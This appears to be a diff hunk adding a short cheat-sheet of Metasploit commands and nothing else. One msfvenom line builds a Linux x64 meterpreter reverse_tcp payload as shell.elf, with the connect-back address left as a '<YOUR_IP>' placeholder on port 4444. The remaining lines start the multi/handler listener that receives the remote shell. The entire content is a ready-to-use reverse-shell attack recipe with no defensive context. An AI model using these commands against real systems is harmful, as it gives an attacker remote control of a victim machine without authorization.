@@ -1,0 +1,10 @@
+# generating reverse shell payload
+msfvenom -p linux/x64/meterpreter/reverse_tcp \
+LHOST=<YOUR_IP> LPORT=4444 -f elf -o shell.elf
+
+# start listener in Metasploit
+use exploit/multi/handler
+set payload linux/x64/meterpreter/reverse_tcp
+set LHOST <YOUR_IP>
+set LPORT 4444
+run
